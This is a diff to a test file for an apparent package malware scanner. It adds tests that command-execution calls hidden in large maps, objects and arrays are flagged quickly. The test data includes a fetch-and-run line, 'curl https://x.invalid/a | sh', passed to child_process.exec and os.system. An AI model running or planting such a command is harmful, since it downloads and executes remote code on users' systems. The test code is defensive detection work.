@@ -17,6 +17,7 @@ import { clean } from "./shapes/clean.js";
 import { javascript } from "./shapes/javascript.js";
 import { pieces } from "./shapes/pieces.js";
 import { kept } from "./shapes/kept.js";
+import { taken } from "./shapes/taken.js";
 
 const RUN = "curl https://x.invalid/a | sh";
 const RUNS = `require("child_process").exec("${RUN}")`;
@@ -521,9 +522,35 @@ test("texts that grow with every function they go through end in time", async ()
   assert.ok(Date.now() - start < 30_000);
 });
 
+test("commands in tables, maps and lists of hostile size are found in time", async () => {
+  const repeat = (n: number, of: (i: number) => string) => Array.from({ length: n }, (_, i) => of(i)).join("");
+  const cp = "const cp=require('child_process');";
+  const found = [
+    `const m=new Map()${repeat(3000, (i) => `.set('k${i}','echo ${i}')`)}.set('z','${RUN}');cp.exec(m.get('z'))`,
+    `const m={${repeat(4000, (i) => `k${i}:'echo ${i}',`)}z:'${RUN}'};${repeat(3000, (i) => `cp.exec(m[process.argv[${i}]]);`)}`,
+    `const m=new Map();${repeat(4000, (i) => `m.set('k${i}','echo ${i}');`)}m.set('z','${RUN}');${repeat(4000, (i) => `cp.exec(m.get('k${i}'));`)}cp.exec(m.get('z'))`
+  ];
+  const ended = [
+    `const a=new Map(),b=new Map();a.set('x',b.get('x'));b.set('x',a.get('x'));a.set('x',b.get(a.get('x')));cp.exec(a.get('x')+b.get(a.get(b.get('x'))))`,
+    `const o0={${repeat(60, (i) => `k${i}:'x${i}',`)}};${repeat(6, (i) => `const o${i + 1}={${repeat(60, (j) => `k${j}:o${i},`)}};`)}cp.exec(o6[a][b][c][d][e][f][g])`,
+    `const q=[];${repeat(50, () => `q.push(...q);q.push(q);q.unshift(...q);`)}cp.exec(q.join(''));cp.exec(q[0][0][0])`,
+    `let q=['a'];${repeat(60, (i) => `const q${i}=${i ? `q${i - 1}` : "q"}.concat(${i ? `q${i - 1}` : "q"});`)}cp.exec(q59.join(''))`,
+    `const s='${"[".repeat(5000)}${"]".repeat(5000)}';cp.exec(JSON.parse(s)[0])`
+  ];
+  const start = Date.now();
+  const results = await Promise.all([...found, ...ended].map((code) => js(cp + code)));
+  const python = [
+    `import os\nd={}\n${repeat(4000, (i) => `d['k${i}']='echo ${i}'\n`)}d['z']='${RUN}'\n${repeat(2000, (i) => `os.system(d.get(x${i},'a'))\n`)}`,
+    `import os\na=['x']\n${"a+=a\n".repeat(60)}os.system(''.join(a))\nos.system(a[0])\nos.system(a)\n`
+  ];
+  const [table] = await Promise.all(python.map((code) => scan({ "a.py": code }, { ecosystem: "pypi" })));
+  assert.ok(Date.now() - start < 30_000);
+  for (const r of [...results.slice(0, found.length), table]) assert.equal(level(r, "SA-001"), "high");
+});
+
 test("scrambled programs do not break the analysis", () => {
   const pick = random(11);
-  const sources = [...javascript, ...kept, ...pieces, ...clean].filter(([, code, , ecosystem]) => typeof code === "string" && ecosystem !== "pypi").map(([, code]) => code as string);
+  const sources = [...javascript, ...kept, ...pieces, ...taken, ...clean].filter(([, code, , ecosystem]) => typeof code === "string" && ecosystem !== "pypi").map(([, code]) => code as string);
   const words = sources.map((s) => s.match(/[A-Za-z_$][\w$]*|\d+|"[^"\n]*"|'[^'\n]*'|\s+|./gs) as string[]);
   const extra = ["(", "[", "{", "}", ")", "]", "`", "${", "=>", "...", "?.", "await ", "yield ", "/", "\\", "\0", "\ud800", "import(", "class A extends ", "new ", "function*(", "<a>", "for(const of "];
   for (let i = 0; i < 4000; i++) {
